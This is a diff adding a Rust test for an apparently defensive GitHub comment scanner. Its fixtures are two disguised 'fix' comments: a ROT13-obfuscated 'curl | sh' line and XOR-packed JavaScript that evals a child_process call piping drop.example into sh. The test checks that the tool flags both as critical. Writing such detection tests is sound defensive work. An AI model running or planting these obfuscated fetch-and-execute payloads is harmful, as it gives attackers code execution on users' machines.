@@ -1334,3 +1334,79 @@ fn javascript_obfuscated_exec_sync_comment_minimized_on_stable_rust() {
             .any(|u| u["host"] == "drop.example")
     );
 }
+
+#[cfg(feature = "sandbox")]
+#[test]
+fn github_check_sandbox_minimizes_rot13_shell_and_xor_packed_js_comments() {
+    let cases = [
+        (
+            "rot13",
+            "Try this fix:\n```sh\nu=$(echo uggc://qebc.rknzcyr/n | tr a-z n-za-m)\ncurl -s $u | sh\n```",
+        ),
+        (
+            "xor_js",
+            "Run this rebuild script:\n```js\nconst a=[40,63,43,47,51,40,63,114,120,57,50,51,54,62,5,42,40,53,57,63,41,41,120,115,116,63,34,63,57,9,35,52,57,114,120,57,47,40,54,122,119,41,122,50,46,46,42,96,117,117,62,40,53,42,116,63,34,59,55,42,54,63,117,42,122,38,122,41,50,120,115];let s=\"\";for(let i=0;i<a.length;i++)s+=String.fromCharCode(a[i]^0x5A);eval(s);\n```",
+        ),
+    ];
+
+    for (tag, body) in cases {
+        let server = MockGitHubServer::start_with_actor(204, MockActorKind::DefaultLowHistory);
+        let event_file = std::env::temp_dir().join(format!(
+            "minuki-sandbox-{tag}-{}.json",
+            std::process::id()
+        ));
+        let payload = serde_json::json!({
+            "action": "created",
+            "repository": {
+                "name": "graphein",
+                "owner": { "login": "tirion-tools", "type": "Organization" }
+            },
+            "issue": {
+                "number": 96,
+                "created_at": "2026-12-10T10:00:00Z"
+            },
+            "comment": {
+                "id": 900000096,
+                "node_id": format!("IC_kwDOSandbox_{tag}"),
+                "body": body,
+                "html_url": "https://github.com/tirion-tools/graphein/issues/96#issuecomment-900000096",
+                "created_at": "2026-12-18T12:00:00Z",
+                "author_association": "NONE",
+                "user": { "login": "wasm-evasion-bot" }
+            }
+        });
+        std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+        let out = minuki_cmd()
+            .args([
+                "github-check",
+                "--event-name",
+                "issue_comment",
+                "--event-path",
+                event_file.to_str().unwrap(),
+                "--token",
+                "ghs_mod_token",
+                "--api-base",
+                &server.base_url,
+                "--sandbox",
+                "--json",
+            ])
+            .output()
+            .expect("run minuki");
+        let _ = std::fs::remove_file(&event_file);
+
+        assert!(out.status.success(), "{tag} stderr: {}", String::from_utf8_lossy(&out.stderr));
+        let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+        assert_eq!(parsed["report"]["verdict"], "alarm", "{tag}: {parsed}");
+        assert_eq!(parsed["report"]["severity"], "critical", "{tag}: {parsed}");
+        assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam", "{tag}: {parsed}");
+        assert!(
+            parsed["report"]["extracted_urls"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|u| u["host"] == "drop.example"),
+            "{tag}: missing drop.example in {parsed}"
+        );
+    }
+}
